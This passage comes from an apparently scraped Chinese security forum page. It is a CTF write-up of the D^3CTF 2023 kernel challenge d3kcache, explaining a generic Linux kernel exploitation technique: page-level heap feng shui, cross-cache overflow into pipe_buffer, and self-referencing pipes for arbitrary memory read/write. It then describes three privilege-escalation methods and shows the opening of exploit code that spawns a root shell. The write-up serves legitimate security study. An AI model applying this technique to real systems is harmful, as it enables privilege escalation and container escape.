+    <dd><a href="home.php?mod=follow&do=follower&uid=1999258" target="_blank" class="xi2">129</a></dd>
+  </span>
+  <span class="cr-ext3" amount="0 点">
+    <dt>贡献值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext2">
+    <dt>吾爱币</dt>
+    <dd>8240 CB</dd>
+  </span>
+  <span class="cr-ext8" amount="0 次">
+    <dt>违规</dt>
+    <dd>0 次</dd>
+  </span>
+  <dt>注册时间</dt>
+  <dd>2023-1-5</dd>
+</dl>
+<ul class="xl xl2 o cl">
+<li class="addflw">
+<a href="home.php?mod=spacecp&amp;ac=follow&amp;op=add&amp;hash=016523f8&amp;fuid=1999258" id="followmod_1999258" title="收听TA" class="xi2" onclick="showWindow('followmod', this.href, 'get', 0);">收听TA</a>
+</li>
+</ul>
+<nav class="toc toc-side relative z-1 transition--300 absolute" id="markdown_toc_46678094"></nav></div>
+</td>
+<td class="plc">
+<div class="pi">
+<div id="fj" class="y">
+<label class="z">电梯直达</label>
+<input type="text" class="px p_fre z" size="2" onkeyup="$('fj_btn').href='forum.php?mod=redirect&ptid=1784403&authorid=0&postno='+this.value" onkeydown="if(event.keyCode==13) {window.location=$('fj_btn').href;return false;}" title="跳转到指定楼层" />
+<a href="javascript:;" id="fj_btn" class="z" title="跳转到指定楼层"><img src="https://static.52pojie.cn/static/image/common/fj_btn.png" alt="跳转到指定楼层" class="vm" /></a>
+</div>
+<strong>
+<a href="thread-1784403-1-1.html"   id="postnum46678094" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<font color=red><b>楼主</b></font></a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<img class="authicn vm" id="authicon46678094" src="https://static.52pojie.cn/static/image/common/online_member.gif" />
+<span class="res-author"><a href="home.php?mod=space&amp;uid=1999258" target="_blank" class="xi2">arttnba3</a><a href="home.php?mod=spacecp&amp;ac=profile&amp;op=verify&amp;vid=2" target="_blank"><img src="https://attach.52pojie.cn/common/c8/common_2_verify_icon.gif" class="vm" alt="论坛大牛" title="论坛大牛" /></a>
+
+</span><em id="authorposton46678094"><span class="poston">发表于</span> 2023-5-12 03:50</em>
+<span class="pipe">|</span>
+<a href="forum.php?mod=viewthread&amp;tid=1784403&amp;page=1&amp;authorid=1999258" rel="nofollow">只看该作者</a>
+<span class="none"><img src="https://static.52pojie.cn/static/image/common/arw_r.gif" class="vm" alt="回帖奖励" /></span>
+<span class="pipe show">|</span><a href="forum.php?mod=viewthread&amp;tid=1784403&amp;extra=page%3D1%26filter%3Ddigest%26digest%3D1&amp;ordertype=1" rel="nofollow" class="show">倒序浏览</a>
+</div>
+</div>
+</div><div class="pct"><style type="text/css">.pcb{margin-right:0}</style><div class="pcb">
+ 
+<div class="t_fsz">
+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_46678094">
+<div class="parsedown-markdown"><h2 id="46678094_0x00.一切开始之前">0x00.一切开始之前</h2>
+<p>在实战中对 Linux kernel 的内存损坏漏洞进行利用往往需要面临诸多挑战，来自硬件与软件层面的诸多保护使得漏洞利用变得困难，内核镜像信息的缺失也令合法攻击载荷的构造变得不可能；现有的一些工作也在尝试寻找无需进行控制流劫持的更具有通用性的攻击手法，如 Pipe Primitive 选择将漏洞形式转换为 DirtyPipe 完成利用，DirtyCred 则将漏洞转换为对内核中的 credentials 结构体的改写以完成利用；但这些利用手法往往仍需要一定级别的权限（例如，至少需要能够读取或执行特权文件），仍然缺乏足够的通用性</p>
+<p>本文我们借助 D^3CTF 2023 的一道 kernel pwn 题目 <a rel="nofollow noopener" href="https://github.com/arttnba3/D3CTF2023_d3kcache" target="_blank" rel="noopener noreferrer nofollow">d3kcache</a> 介绍一种更具有通用性的组合利用手法，其允许我们将绝大多数的内核中的内存损坏漏洞（甚至仅是一个 '\0' 字节的堆溢出），转换为无需任何特权的无限的对物理内存的任意读写能力，并能完美绕过包括 KASLR、SMEP、SMAP 在内的多项主流缓解措施</p>
+<p>通过这项技术，一个恶意的本地攻击者可以在<strong>无需内核镜像信息</strong>的情况下通过已知的内核内存损坏类漏洞完成提权与容器逃逸</p>
+<h2 id="46678094_0x01.题目分析">0x01.题目分析</h2>
+<p>题目逆向起来应该还是比较简单的，在模块初始化函数中创建了一个独立的 <code>kmem_cache</code> ，对象大小为 2048：</p>
+<pre><code class="language-c">#define KCACHE_SIZE 2048
+
+static int d3kcache_module_init(void)
+{
+&nbsp; &nbsp; //...
+
+&nbsp; &nbsp; kcache_jar = kmem_cache_create_usercopy("kcache_jar", KCACHE_SIZE, 0, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; SLAB_HWCACHE_ALIGN | SLAB_PANIC | SLAB_ACCOUNT, 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 0, KCACHE_SIZE, NULL);
+
+&nbsp; &nbsp; memset(kcache_list, 0, sizeof(kcache_list));
+
+&nbsp; &nbsp; return 0;
+}</code></pre>
+<p>自定义的 ioctl 函数提供了分配、追加编辑、释放、读取的一个堆菜单，漏洞便出在追加编辑当中，当写满 2048 字节时存在着一个 <code>\0</code> 字节的溢出：</p>
+<pre><code class="language-c">long d3kcache_ioctl(struct file *__file, unsigned int cmd, unsigned long param)
+{
+&nbsp; &nbsp; //...
+
+&nbsp; &nbsp; switch (cmd) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//...
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case KCACHE_APPEND:
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if (usr_cmd.idx &lt; 0 || usr_cmd.idx &gt;= KCACHE_NUM 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; || !kcache_list[usr_cmd.idx].buf) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; printk(KERN_ALERT "[d3kcache:] Invalid index to write.");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if (usr_cmd.sz &gt; KCACHE_SIZE || 
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; (usr_cmd.sz + kcache_list[usr_cmd.idx].size) &gt;= KCACHE_SIZE) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; size = KCACHE_SIZE - kcache_list[usr_cmd.idx].size;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} else {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; size = usr_cmd.sz;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kcache_buf = kcache_list[usr_cmd.idx].buf;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kcache_buf += kcache_list[usr_cmd.idx].size;
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if (copy_from_user(kcache_buf, usr_cmd.buf, size)) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;kcache_buf[size] = '\0'; /* 漏洞点 */
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;retval = 0;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;break;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//...</code></pre>
+<p>同时查看题目所提供的内核编译文件，可以发现<strong>开启了 Control Flow Integrity 保护</strong>：</p>
+<pre><code>CONFIG_CFI_CLANG=y</code></pre>
+<p>其他的各种常规保护（KPTI、KASLR、Hardened Usercopy、...）基本上都是开启的，这里就不阐述了</p>
+<blockquote>
+<p>当然，做内核漏洞利用自然要默认这些保护都开了：）</p>
+</blockquote>
+<h2 id="46678094_0x02.漏洞利用">0x02.漏洞利用</h2>
+<p>由于题目所在的 <code>kmem_cache</code> 为一个独立的&nbsp;&nbsp;<code>kmem_cache</code> ，因此我们只能考虑 <strong>cross-cache overflow</strong>：<strong>溢出到其他结构体所在页面上完成利用</strong></p>
+<blockquote>
+<p>毕竟你总不能指望在 freelist 相关保护都开启的情况下 free object 的 next 指针刚好在前 8 字节然后覆写又刚好能把 freelist 劫持到有效可控地址上：）</p>
+</blockquote>
+<h3 id="46678094_step.i---页级堆风水构造稳定跨页溢出布局">Step.I - 页级堆风水构造稳定跨页溢出布局</h3>
+<p>为了保证溢出的稳定性，这里笔者使用页级堆风水的方法来构造<strong>预溢出布局</strong></p>
+<h4 id="46678094_基本原理">基本原理</h4>
+<p>页级堆风水是一种其实不算新但是其实还是稍微有点新的利用手法，顾名思义，<strong>页级堆风水</strong>即以内存页为粒度的内存排布方式，而内核内存页的排布对我们来说不仅未知且信息量巨大，因此这种利用手法实际上是让我们<strong>手工构造一个新的已知的页级粒度内存页排布</strong></p>
+<p>首先让我们重新审视 slub allocator 向 buddy system 请求页面的过程，当 freelist page 已经耗空且 partial 链表也为空时（或者 <code>kmem_cache</code> 刚刚创建后进行第一次分配时），其会向 buddy system 申请页面：</p>
+<p><img src="https://s2.loli.net/2023/01/19/yPtXiwzVfxWH7lE.png" alt="image.png" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>接下来让我们重新审视 buddy system ，其基本原理就是以 2 的 order 次幂张内存页作为分配粒度，相同 order 间空闲页面构成双向链表，当低阶 order 的页面不够用时便会从高阶 order 取一份连续内存页拆成两半，其中一半挂回当前请求 order 链表，另一半返还给上层调用者；下图为以 order 2 为例的 buddy system 页面分配基本原理：</p>
+<p><img src="https://s2.loli.net/2023/01/19/79biltjNfACIZcP.gif" alt="page.gif" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>我们不难想到的是：从更高阶 order 拆分成的两份低阶 order 的连续内存页<strong>是物理连续的</strong>，由此我们可以：</p>
+<ul>
+<li>向 buddy system 请求两份连续的内存页</li>
+<li>释放其中一份内存页，在 <code>vulnerable kmem_cache</code> 上堆喷，让其取走这份内存页</li>
+<li>释放另一份内存页，在 <code>victim kmem_cache</code> 上堆喷，让其取走这份内存页</li>
+</ul>
+<p><strong>此时我们便有可能溢出到其他的内核结构体上，从而完成 cross-cache overflow</strong></p>
+<h4 id="46678094_具体利用">具体利用</h4>
+<p>在内核当中有着很多的可以直接向 buddy system 请求页面的 API，这里笔者选用一个来自于 <a rel="nofollow noopener" href="https://googleprojectzero.blogspot.com/2017/05/exploiting-linux-kernel-via-packet.html" target="_blank" rel="noopener noreferrer nofollow">CVE-2017-7308</a> 的方案：</p>
+<p>当我们创建一个 protocol 为 <code>PF_PACKET</code> 的 socket 之后，先调用 <code>setsockopt()</code> 将 <code>PACKET_VERSION</code> 设为&nbsp;&nbsp;<code>TPACKET_V1</code>/ <code>TPACKET_V2</code>，再调用 <code>setsockopt()</code> 提交一个 <code>PACKET_TX_RING</code> ，此时便存在如下调用链：</p>
+<pre><code class="language-c">__sys_setsockopt()
+&nbsp; &nbsp; sock-&gt;ops-&gt;setsockopt()
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;packet_setsockopt() // case PACKET_TX_RING ↓
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;packet_set_ring()
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; alloc_pg_vec()</code></pre>
+<p>在 <code>alloc_pg_vec()</code> 中会创建一个 <code>pgv</code> 结构体，用以分配 <code>tp_block_nr</code> 份 2&lt;sup&gt;order&lt;/sup&gt; 张内存页，其中 <code>order</code> 由 <code>tp_block_size</code> 决定：</p>
+<pre><code class="language-c">static struct pgv *alloc_pg_vec(struct tpacket_req *req, int order)
+{
+&nbsp; &nbsp; unsigned int block_nr = req-&gt;tp_block_nr;
+&nbsp; &nbsp; struct pgv *pg_vec;
+&nbsp; &nbsp; int i;
+
+&nbsp; &nbsp; pg_vec = kcalloc(block_nr, sizeof(struct pgv), GFP_KERNEL | __GFP_NOWARN);
+&nbsp; &nbsp; if (unlikely(!pg_vec))
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;goto out;
+
+&nbsp; &nbsp; for (i = 0; i &lt; block_nr; i++) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pg_vec[i].buffer = alloc_one_pg_vec_page(order);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (unlikely(!pg_vec[i].buffer))
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;goto out_free_pgvec;
+&nbsp; &nbsp; }
+
+out:
+&nbsp; &nbsp; return pg_vec;
+
+out_free_pgvec:
+&nbsp; &nbsp; free_pg_vec(pg_vec, order, block_nr);
+&nbsp; &nbsp; pg_vec = NULL;
+&nbsp; &nbsp; goto out;
+}</code></pre>
+<p>在 <code>alloc_one_pg_vec_page()</code> 中会直接调用 <code>__get_free_pages()</code> 向 buddy system 请求内存页，因此我们可以利用该函数进行大量的页面请求：</p>
+<pre><code class="language-c">static char *alloc_one_pg_vec_page(unsigned long order)
+{
+&nbsp; &nbsp; char *buffer;
+&nbsp; &nbsp; gfp_t gfp_flags = GFP_KERNEL | __GFP_COMP |
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__GFP_ZERO | __GFP_NOWARN | __GFP_NORETRY;
+
+&nbsp; &nbsp; buffer = (char *) __get_free_pages(gfp_flags, order);
+&nbsp; &nbsp; if (buffer)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return buffer;
+&nbsp; &nbsp; //...
+}</code></pre>
+<p>相应地， <code>pgv</code> 中的页面也会在 socket 被关闭后释放：</p>
+<pre><code class="language-c">packet_release()
+&nbsp; &nbsp; packet_set_ring()
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;free_pg_vec()</code></pre>
+<p><code>setsockopt()</code>&nbsp;&nbsp;也可以帮助我们完成<strong>页级堆风水</strong>，当我们耗尽 buddy system 中的 low order pages 后，我们再请求的页面便都是物理连续的，因此此时我们再进行&nbsp;&nbsp;<code>setsockopt()</code>&nbsp;&nbsp;便<strong>相当于获取到了一块近乎物理连续的内存</strong>（为什么是”近乎连续“是因为大量的 <code>setsockopt()</code> 流程中同样会分配大量我们不需要的结构体，从而消耗 buddy system 的部分页面）</p>
+<p>由此，我们可以获得<strong>对一块连续内存的页级掌控</strong>，从而可以这样构造出如下图所示堆布局：</p>
+<ul>
+<li>先释放一部分页面，让 victim object 取得这些页面</li>
+<li>释放一份页面，向题目模块请求分配对象，从而获得该份页面</li>
+<li>再释放一部分页面，让 victim object 取得这些页面</li>
+</ul>
+<p>这样题目所在的页面便会被夹在 victim 对象的页面中间，使得<strong>溢出的稳定性大幅增加</strong></p>
+<p><img src="https://s2.loli.net/2023/05/02/VvPk5nKYmDCWxOs.png" alt="image.png" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<h3 id="46678094_step.ii---fcntl(f\_setpipe\_sz)-更改-pipe\_buffer-所在-slub-大小，跨页溢出构造页级-uaf">Step.II - fcntl(F_SETPIPE_SZ) 更改 pipe_buffer 所在 slub 大小，跨页溢出构造页级 UAF</h3>
+<p>接下来我们考虑溢出的目标对象，相信大家最先想到的应该是万能结构体 <code>msg_msg</code> ，但是在笔者看来这个结构体 <em>仍旧不够强大</em> ，而且在过去的各种漏洞利用当中我们未免也太依赖于 <code>msg_msg</code> 了，所以笔者想要探索一些新的方法：）</p>
+<p>由于仅有一个字节的溢出，毫无疑问的是我们需要寻找一些在结构体头部便有指向其他内核对象的指针的内核对象，我们不难想到的是 <code>pipe_buffer</code> 是一个非常好的的利用对象，其开头有着指向 <code>page</code> 结构体的指针，而 <code>page</code> 的大小仅为 <code>0x40</code> ，可以被 0x100 整除，若我们能够<strong>通过 partial overwrite 使得两个管道指向同一张页面，并释放掉其中一个</strong>，我们便构造出了<strong>页级的 UAF</strong>：</p>
+<p><img src="https://s2.loli.net/2023/05/02/JLZOKejgoPdTkYA.png" alt="original state" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p><img src="https://s2.loli.net/2023/05/02/MwTSWUbeaY9Puro.png" alt="null-byte partial overwrite" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p><img src="https://s2.loli.net/2023/05/02/R3reNIAT1lG7sfw.png" alt="page-level UAF" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>同时<strong>管道的特性还能让我们在 UAF 页面上任意读写</strong>，这真是再美妙不过了：）</p>
+<p>但是有一个小问题，<code>pipe_buffer</code> 来自于 <code>kmalloc-cg-1k</code> ，其会请求 order-2 的页面，而题目模块的对象大小为 2k，其会请求 order-3 的页面，如果我们直接进行不同 order 间的堆风水的话，则利用成功率会大打折扣 :（</p>
+<p>但 pipe 可以被挖掘的潜力远比我们想象中大得多：）现在让我们重新审视 <code>pipe_buffer</code> 的分配过程，其实际上是单次分配 <code>pipe_bufs</code> 个 <code>pipe_buffer</code> 结构体：</p>
+<pre><code class="language-c">struct pipe_inode_info *alloc_pipe_info(void)
+{
+&nbsp; &nbsp; //...
+
+&nbsp; &nbsp; pipe-&gt;bufs = kcalloc(pipe_bufs, sizeof(struct pipe_buffer),
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;GFP_KERNEL_ACCOUNT);</code></pre>
+<p>这里注意到 <code>pipe_buffer</code> <strong>不是一个常量而是一个变量</strong>，那么<strong>我们能否有方法修改 pipe_buffer 的数量？</strong>答案是肯定的，pipe 系统调用非常贴心地为我们提供了 <code>F_SETPIPE_SZ</code> <strong>让我们可以重新分配 pipe_buffer 并指定其数量</strong>：</p>
+<pre><code class="language-c">long pipe_fcntl(struct file *file, unsigned int cmd, unsigned long arg)
+{
+&nbsp; &nbsp; struct pipe_inode_info *pipe;
+&nbsp; &nbsp; long ret;
+
+&nbsp; &nbsp; pipe = get_pipe_info(file, false);
+&nbsp; &nbsp; if (!pipe)
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return -EBADF;
+
+&nbsp; &nbsp; __pipe_lock(pipe);
+
+&nbsp; &nbsp; switch (cmd) {
+&nbsp; &nbsp; case F_SETPIPE_SZ:
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ret = pipe_set_size(pipe, arg);
+//...
+
+static long pipe_set_size(struct pipe_inode_info *pipe, unsigned long arg)
+{
+&nbsp; &nbsp; //...
+
+&nbsp; &nbsp; ret = pipe_resize_ring(pipe, nr_slots);
+
+//...
+
+int pipe_resize_ring(struct pipe_inode_info *pipe, unsigned int nr_slots)
+{
+&nbsp; &nbsp; struct pipe_buffer *bufs;
+&nbsp; &nbsp; unsigned int head, tail, mask, n;
+
+&nbsp; &nbsp; bufs = kcalloc(nr_slots, sizeof(*bufs),
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;GFP_KERNEL_ACCOUNT | __GFP_NOWARN);</code></pre>
+<p>那么我们不难想到的是<strong>我们可以通过 fcntl() 重新分配单个 pipe 的 pipe_buffer 数量，</strong>：</p>
+<ul>
+<li>对于每个 pipe 我们<strong>指定分配 64 个 pipe_buffer，从而使其向 kmalloc-cg-2k 请求对象，而这将最终向 buddy system 请求 order-3 的页面</strong></li>
+</ul>
+<p>由此，我们便成功使得 <code>pipe_buffer</code> 与题目模块的对象<strong>处在同一 order 的内存页上</strong>，从而提高 cross-cache overflow 的成功率</p>
+<p>不过需要注意的是，由于 page 结构体的大小为 0x40，其可以被 0x100 整除，因此若我们所溢出的目标 page 的地址最后一个字节刚好为 <code>\x00</code>，&nbsp;&nbsp;<em>那就等效于没有溢出</em>&nbsp;&nbsp;，因此实际上利用成功率仅为 <code>75%</code> （悲）</p>
+<h3 id="46678094_step.iii---构造二级自写管道，实现任意内存读写">Step.III - 构造二级自写管道，实现任意内存读写</h3>
+<p>有了 page-level UAF，我们接下来考虑向这张页面分配什么结构体作为下一阶段的 victim object</p>
+<p>由于管道本身便提供给我们读写的功能，而我们又能够调整 <code>pipe_buffer</code> 的大小并重新分配结构体，那么再次选择 <code>pipe_buffer</code> 作为 victim object 便是再自然不过的事情：）</p>
+<p><img src="https://s2.loli.net/2023/05/02/lfmP8ZxicbjBNSR.png" alt="image.png" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>接下来我们可以通过 UAF 管道<strong>读取 pipe_buffer 内容，从而泄露出 page、pipe_buf_operations 等有用的数据</strong>（可以在重分配前预先向管道中写入一定长度的内容，从而实现数据读取），由于我们可以通过 UAF 管道直接改写 <code>pipe_buffer</code> ，因此将漏洞转化为 dirty pipe 或许会是一个不错的办法（这也是本次比赛中 NU1L 战队的解法）</p>
+<p>但是 pipe 的强大之处远不止这些，由于我们可以对 UAF 页面上的 <code>pipe_buffer</code> 进行读写，我们可以<strong>继续构造出第二级的 page-level UAF</strong>：</p>
+<p><img src="https://s2.loli.net/2023/05/02/yhNuT7kBj58K6gt.png" alt="secondary page-level UAF" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>为什么要这么做呢？在第一次 UAF 时我们获取到了 page 结构体的地址，而 page 结构体的大小固定为 0x40，<strong>且与物理内存页一一对应</strong>，试想若是我们可以不断地修改一个 pipe 的 page 指针，<strong>则我们便能完成对整个内存空间的任意读写</strong>，因此接下来我们要完成这样的一个利用系统的构造</p>
+<p>再次重新分配 <code>pipe_buffer</code> 结构体到第二级 page-level UAF 页面上，<strong>由于这张物理页面对应的 page 结构体的地址对我们而言是已知的，我们可以直接让这张页面上的 pipe_buffer 的 page 指针指向自身，从而直接完成对自身的修改</strong>：</p>
+<p><img src="https://s2.loli.net/2023/05/02/TYr8WlEushem2i3.png" alt="third-level self-pointing pipe" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>这里我们可以篡改 <code>pipe_buffer.offset</code> 与 <code>pipe_buffer.len</code> 来移动 pipe 的读写起始位置，从而实现无限循环的读写，但是这两个变量会在完成读写操作后重新被赋值，因此这里我们使用<strong>三个管道</strong>：</p>
+<ul>
+<li>第一个管道用以进行内存空间中的任意读写，我们通过修改其 page 指针完成 ：）</li>
+<li>第二个管道用以修改第三个管道，使其写入的起始位置指向第一个管道</li>
+<li>第三个管道用以修改第一个与第二个管道，使得第一个管道的 pipe 指针指向指定位置、第二个管道的写入起始位置指向第三个管道</li>
+</ul>
+<p>通过这三个管道之间互相循环修改，我们便<strong>实现了一个可以在内存空间中进行近乎无限制的任意读写系统</strong> ：）</p>
+<h3 id="46678094_step.iv---提权">Step.IV - 提权</h3>
+<p>有了内存空间中的任意读写，提权便是非常简便的一件事情了，这里笔者给出三种提权方法：）</p>
+<h4 id="46678094_方法一、修改当前进程的-task\_struct-的-cred-为-init\_cred">方法一、修改当前进程的 task_struct 的 cred 为 init_cred</h4>
+<p><code>init_cred</code> 为有着 root 权限的 cred，我们可以直接将当前进程的 cred 修改为该 cred 以完成提权，这里iwom可以通过 <code>prctl(PR_SET_NAME, "arttnba3pwnn");</code> 修改 <code>task_struct.comm</code> ，从而方便搜索当前进程的 <code>task_struct</code> 在内存空间中的位置：）</p>
+<p>不过 <code>init_cred</code> 的符号有的时候是不在 <code>/proc/kallsyms</code> 中导出的，我们在调试时未必能够获得其地址，因此这里笔者选择通过解析 <code>task_struct</code> 的方式向上一直找到 <code>init</code> 进程（所有进程的父进程）的 <code>task_struct</code> ，从而获得 <code>init_cred</code> 的地址：</p>
+<p><img src="https://s2.loli.net/2023/05/02/jO5GwFnmSxkr3fg.png" alt="image.png" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<h4 id="46678094_方法二、内核页表解析获取内核栈物理地址，利用直接映射区覆写内核栈完成-rop">方法二、内核页表解析获取内核栈物理地址，利用直接映射区覆写内核栈完成 ROP</h4>
+<p><strong>开启了 CFI 并不代表我们便不能够在内核空间中进行任意代码执行了，作为一名黑客没有什么是不可能的，所因此我们仍然要进行任意代码执行：）</strong>（←有点中二的一个人</p>
+<p>由于 page 结构体数组与物理内存页一一对应的缘故，我们可以很轻易地在物理地址与 page 结构体地址间进行转换，而在页表当中存放的是物理地址，我们不难想到的是<strong>我们可以通过解析当前进程的页表来获取到内核栈的物理地址，从而获取到内核栈对应的 page</strong>，之后我们可以<strong>直接向内核栈上写 ROP chain 来完成任意代码执行</strong></p>
+<p>页表的地址可以通过 <code>mm_struct</code> 获取， <code>mm_struct</code> 地址可以通过 <code>task_struct</code> 获取，内核栈地址同样可以通过 <code>task_struct</code> 获取，那么这一切其实是水到渠成的事情：</p>
+<p><img src="https://s2.loli.net/2023/05/02/sRVcEax3wHApBW2.png" alt="image.png" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<blockquote>
+<p>但这种方法有一个缺陷，我们会<strong>有一定概率没法直接写到当前进程的内核栈上</strong>（也不知道写哪去了），从而导致 ROP 失败，<strong>原因不明</strong></p>
+<p>&gt; 笔者暂时没有发现整个过程的原理存在缺陷的地方，甚至尝试多次重新解析页表（得到的内核栈地址不变）然后写入数据后仍旧无事发生，也不知道究竟是哪出了问题 ：(</p>
+</blockquote>
+<h4 id="46678094_方法三、内核页表解析获取代码段物理地址，改写内核页表建立新映射实现-usma">方法三、内核页表解析获取代码段物理地址，改写内核页表建立新映射实现 USMA</h4>
+<p>既然我们能够进行内存空间中的任意读写，<strong>直接改写内核代码段也是一个实现任意代码执行的好办法</strong>，但是直接映射区对应的内核代码段区域<strong>没有可写入权限，直接写会导致 kernel panic :（</strong></p>
+<p>但是改写内核代码段本质上便是向对应的物理页写入数据，而我们又能够读写进程页表，<strong>我们直接在用户空间建立一个到内核代码段对应物理内存的映射就能改写内核代码段了：）</strong></p>
+<p>方便起见，我们可以先通过 <code>mmap()</code> 随便映射一块内存，之后改写 <code>mmap()</code> 的虚拟地址在页表中对应的物理地址即可，这种方法本质上其实就是 <a rel="nofollow noopener" href="https://vul.360.net/archives/391" target="_blank" rel="noopener noreferrer nofollow">用户态映射攻击</a>：</p>
+<p><img src="https://s2.loli.net/2023/05/02/U3BEbFTsZiy48NQ.png" alt="image.png" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<h3 id="46678094_final-exploitation">Final Exploitation</h3>
+<p>最终的完整 exp 如下，<strong>同时包含笔者所给出的三种提权手段的代码</strong>：</p>
+<pre><code class="language-c">#define _GNU_SOURCE
+#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;fcntl.h&gt;
+#include &lt;string.h&gt;
+#include &lt;sched.h&gt;
+#include &lt;sys/prctl.h&gt;
+#include &lt;sys/ioctl.h&gt;
+#include &lt;sys/socket.h&gt;
+#include &lt;sys/mman.h&gt;
+
+/**
+ * I - fundamental functions
+ * e.g. CPU-core binder, user-status saver, etc.
+ */
+
+size_t kernel_base = 0xffffffff81000000, kernel_offset = 0;
+size_t page_offset_base = 0xffff888000000000, vmemmap_base = 0xffffea0000000000;
+size_t init_task, init_nsproxy, init_cred;
+
+size_t direct_map_addr_to_page_addr(size_t direct_map_addr)
+{
+&nbsp; &nbsp; size_t page_count;
+
+&nbsp; &nbsp; page_count = ((direct_map_addr & (~0xfff)) - page_offset_base) / 0x1000;
+
+&nbsp; &nbsp; return vmemmap_base + page_count * 0x40;
+}
+
+void err_exit(char *msg)
+{
+&nbsp; &nbsp; printf("\033[31m\033[1m[x] Error at: \033[0m%s\n", msg);
+&nbsp; &nbsp; sleep(5);
+&nbsp; &nbsp; exit(EXIT_FAILURE);
+}
+
+/* root checker and shell poper */
+void get_root_shell(void)
+{
+&nbsp; &nbsp; if(getuid()) {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;puts("\033[31m\033[1m[x] Failed to get the root!\033[0m");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sleep(5);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(EXIT_FAILURE);
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; puts("\033[32m\033[1m[+] Successful to get the root. \033[0m");
+&nbsp; &nbsp; puts("\033[34m\033[1m<li> Execve root shell now...\033[0m");
+
+&nbsp; &nbsp; system("/bin/sh");
+
+&nbsp; &nbsp; /* to exit the process normally, instead of segmentation fault */
+&nbsp; &nbsp; exit(EXIT_SUCCESS);
+}
+
+/* userspace status saver */
